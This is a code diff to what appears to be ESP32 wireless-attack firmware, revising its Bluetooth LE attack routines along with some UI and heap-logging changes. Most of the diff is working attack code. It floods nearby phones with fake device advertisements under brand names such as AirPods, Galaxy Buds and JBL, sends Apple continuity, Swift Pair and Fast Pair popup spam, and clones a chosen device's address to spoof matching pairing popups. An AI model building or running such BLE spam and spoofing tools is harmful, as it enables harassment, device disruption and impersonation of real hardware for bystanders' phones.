@@ -307,6 +307,16 @@ bool animTick() {
 }
 
 // ---- synthetic run-log generator (no radio activity whatsoever) ----
+// Short wait that still lets a BOOT tap register (returns true if it did).
+bool waitBack(uint32_t ms) {
+  const uint32_t t0 = millis();
+  while (millis() - t0 < ms) {
+    if (uiBackTap()) return true;
+    delay(4);
+  }
+  return false;
+}
+
 void pushLog(const char *s) {
   snprintf(logLines[logHead], sizeof logLines[0], "%s", s);
   logHead = (logHead + 1) % LOG_N;
@@ -387,7 +397,7 @@ void drawPick() {
     int n = wifiApCount();
     if (n == 0) {
       bool scanning = wifiScanning();
-      kit::message(nullptr, scanning ? "Scanning..." : "No networks",
+      kit::message(ICON_WIFI, scanning ? "Scanning..." : "No networks",
                    scanning ? "Listening for access points" : "None heard nearby",
                    kit::accent());
       kit::footer(nullptr, nullptr, true);
@@ -401,7 +411,7 @@ void drawPick() {
   if (spec->target == Tgt::BleDevice) {
     int n = bleAdvertiserCount();
     if (n == 0) {
-      kit::message(nullptr, "Scanning...", "Listening for BLE advertisers", kit::accent());
+      kit::message(ICON_BLUETOOTH, "Scanning...", "Listening for BLE advertisers", kit::accent());
       kit::footer(nullptr, nullptr, true);
       return;
     }
@@ -892,32 +902,37 @@ uint8_t buildBleBeacon(uint8_t *out) {
   out[30] = 0;
   return 31;
 }
-// Beacon spam that actually surfaces a device: cycle the payloads other
-// projects use (AirPods, Galaxy Buds, Apple TV setup, iBeacon) instead of one
-// random UUID nobody displays.
+// Beacon spam: fake Bluetooth names. Each burst is a connectable advertiser
+// carrying a random local name and a fresh address, so a phone's Bluetooth
+// settings list fills with new "devices". (Sour Apple lives in its own attack.)
+static const char *SPAM_NAMES[] = {
+    "JBL Flip 6", "Galaxy Buds2", "AirPods Pro", "Sony WH-1000XM5", "Tile Mate",
+    "Mi Band 8", "Pixel Buds", "Bose QC45", "Soundcore 3", "Anker Buds",
+    "Xbox Controller", "Surface Buds", "Echo Buds", "Fire TV Stick", "Roku Speaker",
+    "Logitech MX", "Keychron K3", "Hue Bulb", "Ring Doorbell", "Marshall Emberton"};
+constexpr int SPAM_NAME_N = sizeof(SPAM_NAMES) / sizeof(SPAM_NAMES[0]);
+char lastSpamName[30] = {};
+
+uint8_t buildNamedAdv(uint8_t *out, const char *name) {
+  out[0] = 0x02; out[1] = 0x01; out[2] = 0x06;   // flags
+  const char *nm = (name && name[0]) ? name : SPAM_NAMES[esp_random() % SPAM_NAME_N];
+  int n = (int)strnlen(nm, 26);
+  if (n < 1) n = 1;
+  out[3] = (uint8_t)(n + 1);
+  out[4] = 0x09;                                  // complete local name
+  memcpy(out + 5, nm, n);
+  return (uint8_t)(5 + n);
+}
+
 uint8_t buildBeaconSpam(uint8_t *out, int idx) {
-  static const uint8_t AIRPODS[19] = {0x1e,0xff,0x4c,0x00,0x07,0x19,0x07,0x0e,
-                                      0x20,0x75,0xaa,0x30,0x01,0x00,0x00,0x45,
-                                      0x12,0x12,0x12};
-  static const uint8_t BUDS[13] = {0x1a,0xff,0x75,0x00,0x01,0x00,0x02,0x00,
-                                   0x01,0x03,0x00,0x03,0x00};
-  static const uint8_t APPLETV[23] = {0x16,0xff,0x4c,0x00,0x04,0x04,0x2a,0x00,
-                                      0x00,0x00,0x0f,0x05,0xc1,0x01,0x60,0x4c,
-                                      0x95,0x00,0x00,0x10,0x00,0x00,0x00};
-  switch (idx % 4) {
-    case 0: case 1:
-      memcpy(out, AIRPODS, sizeof AIRPODS);
-      out[7] = idx % 4 == 0 ? 0x0e : 0x0f;      // AirPods Pro / Gen2
-      for (int i = 19; i < 31; ++i) out[i] = (uint8_t)esp_random();
-      return 31;
-    case 2:
-      memcpy(out, BUDS, sizeof BUDS);
-      for (int i = 13; i < 27; ++i) out[i] = (uint8_t)esp_random();
-      return 27;
-    default:
-      memcpy(out, APPLETV, sizeof APPLETV);
-      return 23;
-  }
+  (void)idx;
+  const char *base = SPAM_NAMES[esp_random() % SPAM_NAME_N];
+  if (esp_random() & 1)
+    snprintf(lastSpamName, sizeof lastSpamName, "%s %02X", base,
+             (unsigned)(esp_random() & 0xff));
+  else
+    snprintf(lastSpamName, sizeof lastSpamName, "%s", base);
+  return buildNamedAdv(out, lastSpamName);
 }
 
 uint8_t buildNameAdv(uint8_t *out, const char *name) {
@@ -1110,6 +1125,7 @@ void portalTick() {
     while (n < (int)sizeof req - 1 && millis() - start < 1200) {
       while (c.available() && n < (int)sizeof req - 1) req[n++] = (char)c.read();
       if (n && strstr(req, "\r\n\r\n")) break;
+      if (uiBackTap()) { c.stop(); return; }
       delay(1);
     }
     req[n] = 0;
@@ -1364,7 +1380,9 @@ bool attackTick() {
                                    : APPLE_AUDIO[(atkStep + i) % APPLE_AUDIO_N];
         uint8_t d[31];
         const uint8_t n = buildApplePacket(d, model, setup);
-        if (bleBurst(d, n, false, (uint16_t)iv)) delay(25); // real airtime each
+        if (bleBurst(d, n, false, (uint16_t)iv)) {        // real airtime each
+          if (waitBack(25)) return true;
+        }
       }
       atkStep += count;
       return true;
@@ -1389,7 +1407,7 @@ bool attackTick() {
       uint8_t d[31];
       const uint8_t n = buildSwiftPair(d, m);
       bleBurst(d, n, true, (uint16_t)iv);
-      if (!spam) { delay(200); bleAdvStop(); atkStep = 1; }
+      if (!spam) { if (waitBack(200)) return true; bleAdvStop(); atkStep = 1; }
       return true;
     }    case 11: {
       const uint32_t iv = (uint32_t)paramFind("nterval", 60);
@@ -1406,7 +1424,7 @@ bool attackTick() {
       atkAt = now;
       uint8_t d[31];
       const uint8_t n = buildBeaconSpam(d, atkStep++);
-      bleBurst(d, n, false, (uint16_t)iv);
+      if (bleBurst(d, n, true, (uint16_t)iv)) pushLog(lastSpamName);
       return true;
     }
     case 13: {
@@ -1416,7 +1434,7 @@ bool attackTick() {
       uint8_t d[31];
       uint8_t n = 0;
       bool conn = false;
-      switch (atkStep++ % 4) {
+      switch (atkStep++ % 6) {
         case 0: {
           const bool setup = (atkStep & 1) != 0;
           const uint8_t model = setup ? APPLE_SETUP[atkStep % APPLE_SETUP_N]
@@ -1424,9 +1442,11 @@ bool attackTick() {
           n = buildApplePacket(d, model, setup);
           break;
         }
-        case 1: n = buildSwiftPair(d, "Swift Pair"); conn = true; break;
+        case 1: n = buildSwiftPair(d, swiftName(1)); conn = true; break;
         case 2: n = buildFastPair(d, FASTPAIR_MODELS[atkStep % FASTPAIR_N]); conn = true; break;
-        default: n = buildBleBeacon(d); break;
+        case 3: n = buildBeaconSpam(d, 2); break;              // Galaxy Buds
+        case 4: n = buildNamedAdv(d, nullptr); conn = true; break;
+        default: n = buildBeaconSpam(d, 4); conn = true; break; // named advertiser
       }
       bleBurst(d, n, conn, (uint16_t)iv);
       return true;
@@ -1439,7 +1459,14 @@ bool attackTick() {
       char name[30];
       snprintf(name, sizeof name, "%s", selBle.name[0] ? selBle.name : "BLE Device");
       uint8_t d[31];
-      const uint8_t n = buildNameAdv(d, name);
+      uint8_t n;
+      if (strstr(name, "AirPod") || strstr(name, "Beats")) {
+        // Advertise Apple continuity so the popup matches the cloned address.
+        const uint8_t model = (strstr(name, "Pro") ? 0x0e : 0x0f);
+        n = buildApplePacket(d, model, false);
+      } else {
+        n = buildNamedAdv(d, name);   // AirTag/Tile/etc. show by name
+      }
       bleBurst(d, n, true, (uint16_t)iv, selBle.address);
       return true;
     }
@@ -1533,7 +1560,7 @@ bool attackTick() {
 }
 
 void startRun() {
-  Serial.printf("[atk] start idx=%d\n", activeIdx);
+  Serial.printf("[atk] start idx=%d heap=%u\n", activeIdx, (unsigned)ESP.getFreeHeap());
   stage = Stage::Run;
   runAt = lastEvt = pulseAt = millis();
   logFill = logHead = 0;
@@ -1721,6 +1748,13 @@ bool atkBack() {
 
 bool atkTick() {
   if (!spec) return false;
+  // Watch for heap exhaustion during long transmit runs (a leak here is what
+  // reboots the device after minutes of BLE spam).
+  static uint32_t heapAt = 0;
+  if (stage == Stage::Run && millis() - heapAt >= 5000) {
+    heapAt = millis();
+    Serial.printf("[atk] heap=%u\n", (unsigned)ESP.getFreeHeap());
+  }
   bool redraw = false;
   if (stage == Stage::Pick) {
     if (spec->target == Tgt::WifiAp) {
